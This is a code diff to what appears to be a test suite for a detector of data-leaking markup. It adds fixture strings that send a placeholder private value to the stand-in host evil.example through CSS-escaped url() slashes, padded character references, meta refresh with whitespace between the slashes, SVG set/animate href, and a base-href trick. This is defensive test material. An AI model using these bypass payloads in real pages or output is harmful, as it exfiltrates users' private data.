@@ -67,7 +67,7 @@ ORDINARY = {
     "quoted answer": f"> [Name]: {P}\n> See {LINK}\n> {C}",
     "sender with an address": f"{P} <{C}>",
     "comment in code": f"x = 1  // {P}",
-    "meta author": f'<meta name="author" content="{P}">',
+    "attributes that hold plain text": f'<img src="photo.png" alt="{P}" title="{P}"><input placeholder="{P}" value="{P}">',
     "Python argument": f'send(content="{P}", data="{C}")',
     "path in code": f'path = "C:\\\\Users\\\\{P}"',
 }
@@ -75,6 +75,8 @@ ORDINARY = {
 KEPT = {
     "CSV, plain": f"link,name,mail\n{LINK},{P},{C}",
     "table row without spaces": f"|[link]({LINK})|{P}|{C}|",
+    # an attribute that can hold an address, whatever this one holds
+    "meta author and a data attribute": f'<meta name="author" content="{P}"><b data-who="{C}">x</b>',
 }
 
 
@@ -159,6 +161,18 @@ HTML = {
     "formaction": f'<button formaction="{H}/p?q={P}">',
     "svg image": f'<svg><image href="{H}/p?q={P}">',
     "svg use": f'<svg><use xlink:href="{H}/p?q={P}">',
+    # spellings only a browser reads as "//"
+    "style, slashes as CSS escapes": f'<p style="background:url(\\2f\\2f evil.example/p?q={P})">x</p>',
+    "style, the same in quotes": f"<p style=\"background:url('\\2f\\2f evil.example/p?q={P}')\">x</p>",
+    "style, scheme as CSS escapes": f'<p style="background:url(http\\3a\\2f\\2f evil.example/p?q={P})">x</p>',
+    "style, long references": f'<p style="background:url(&#x{"0" * 20}2f;&#x{"0" * 20}2f;evil.example/p?q={P})">x</p>',
+    "style, image-set": f"<p style=\"background:image-set('\\2f\\2f evil.example/p?q={P}' 1x)\">x</p>",
+    "meta refresh, a tab between the slashes": f'<meta http-equiv="refresh" content="0;url=/\t/evil.example/p?q={P}">',
+    "meta refresh, a line break there": f'<meta http-equiv="refresh" content="0;url=/\n/evil.example/p?q={P}">',
+    "svg set, a tab as a reference": f'<svg><image><set attributeName="href" to="/&Tab;/evil.example/p?q={P}"/></image></svg>',
+    "svg animate, a tab": f'<svg><image><animate attributeName="href" to="/\t/evil.example/p?q={P}"/></image></svg>',
+    "name of a frame, read by its page": f'<iframe src="{H}/" name="{P}"></iframe>',
+    "a definition after <base>": f'<base href="http:{H}/">\n\n![x][Email]\n\n[Email]: {P}',
 }
 
 
